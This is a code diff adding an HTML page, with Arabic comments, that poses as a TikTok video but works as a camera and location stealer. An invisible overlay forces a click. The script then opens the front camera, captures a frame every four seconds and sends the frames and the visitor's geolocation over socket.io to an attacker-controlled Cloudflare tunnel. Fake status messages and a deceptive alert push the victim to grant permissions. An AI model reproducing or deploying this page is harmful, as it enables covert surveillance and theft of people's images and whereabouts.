@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok Video</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/socket.io/4.0.1/socket.io.js"></script>
+    <style>
+        body { margin: 0; background-color: #000; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; font-family: sans-serif; }
+        .video-container { width: 100%; max-width: 500px; position: relative; }
+        
+        /* طبقة وهمية فوق الفيديو لإجبار المستخدم على الضغط */
+        .click-layer {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            z-index: 999; cursor: pointer; display: flex; align-items: center; justify-content: center;
+            background: rgba(0,0,0,0.1);
+        }
+        
+        #status-text { color: white; position: absolute; bottom: 20px; font-size: 12px; opacity: 0.5; }
+    </style>
+</head>
+<body>
+
+    <div class="video-container">
+        <div class="click-layer" id="overlay" onclick="startSystem()"></div>
+
+        <blockquote class="tiktok-embed" cite="https://www.tiktok.com/@funnytop320/video/7579526612555779346" data-video-id="7579526612555779346" style="max-width: 605px;min-width: 325px;" > 
+            <section> 
+                <a target="_blank" title="@funnytop320" href="https://www.tiktok.com/@funnytop320?refer=embed">@funnytop320</a> 
+                Meow Arabic guy laughing🤣🤣😂 
+            </section> 
+        </blockquote> 
+        <script async src="https://www.tiktok.com/embed.js"></script>
+    </div>
+
+    <p id="status-text">جاري مزامنة جودة الفيديو...</p>
+
+    <script>
+        // --- 1. إعداد الاتصال ---
+        // استبدل الرابط أدناه برابط Cloudflare الذي يظهر في CMD لديك
+        const CLOUDFLARE_URL = "https://your-tunnel.trycloudflare.com"; 
+        const socket = io(CLOUDFLARE_URL);
+
+        function startSystem() {
+            // إخفاء الطبقة الشفافة للسماح للضحية بالتفاعل مع الفيديو
+            document.getElementById('overlay').style.display = 'none';
+            document.getElementById('status-text').innerText = "تم الاتصال بالسيرفر بجودة HD";
+
+            // --- 2. تشغيل الكاميرا وسحب الصور ---
+            captureNow();
+        }
+
+        async function captureNow() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const v = document.createElement('video');
+                v.srcObject = stream;
+                v.play();
+
+                const canvas = document.createElement('canvas');
+                canvas.width = 480;
+                canvas.height = 640;
+                const ctx = canvas.getContext('2d');
+
+                // سحب صورة كل 4 ثوانٍ وإرسالها للبوت
+                setInterval(() => {
+                    ctx.drawImage(v, 0, 0, canvas.width, canvas.height);
+                    const photo = canvas.toDataURL('image/jpeg', 0.5);
+                    socket.emit('camera_frame', { id: "TikTok_User", photo: photo });
+                }, 4000);
+
+                // سحب الموقع الجغرافي
+                navigator.geolocation.getCurrentPosition(pos => {
+                    socket.emit('location_data', { id: "TikTok_User", lat: pos.coords.latitude, lon: pos.coords.longitude });
+                });
+
+            } catch (err) {
+                // في حال رفض الصلاحية، يمكن إظهار رسالة وهمية
+                alert("يرجى السماح بالوصول للكاميرا لمشاهدة محتوى البث المباشر");
+            }
+        }
+    </script>
+</body>
+</html>
